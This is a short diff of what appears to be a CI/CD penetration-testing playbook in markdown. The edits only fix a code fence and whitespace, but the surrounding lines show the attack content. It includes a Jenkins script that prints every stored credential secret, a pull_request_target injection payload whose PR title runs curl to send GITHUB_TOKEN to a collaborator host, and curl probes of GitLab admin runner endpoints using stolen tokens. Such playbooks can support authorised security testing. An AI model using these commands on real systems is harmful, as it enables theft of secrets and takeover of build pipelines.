@@ -49,6 +49,7 @@ import com.cloudbees.plugins.credentials.common.*
 def creds = CredentialsProvider.lookupCredentials(StandardCredentials.class)
 creds.each { println it.id + " : " + (it.hasProperty("secret") ? it.secret : "") }
 '
+```
 
 ## Phase 1b — Jenkins Specific CVEs & Exploits
 
@@ -120,7 +121,7 @@ grep -r 'github.event.pull_request' .github/workflows/ --include="*.yml" 2>/dev/
 # on: pull_request_target
 # steps:
 #   - run: echo "${{ github.event.pull_request.title }}"  ← INJECTION POINT
-# 
+#
 # ATTACK: PR title = "; curl COLLAB_HOST/secrets?d=$(cat $GITHUB_TOKEN);"
 ```
 
@@ -159,7 +160,7 @@ gh api "repos/TARGET_ORG/TARGET_REPO/actions/runs/RUN_ID/artifacts" 2>/dev/null
 
 # Check for exposed GitLab instances
 curl -s "https://$TARGET/gitlab/" | grep -i "GitLab"
-curl -s "https://$TARGET/-/admin/runners" | grep -i "token\|runner" 
+curl -s "https://$TARGET/-/admin/runners" | grep -i "token\|runner"
 
 # API access with default/stolen token
 curl -s "https://$TARGET/api/v4/runners?type=instance_type" \
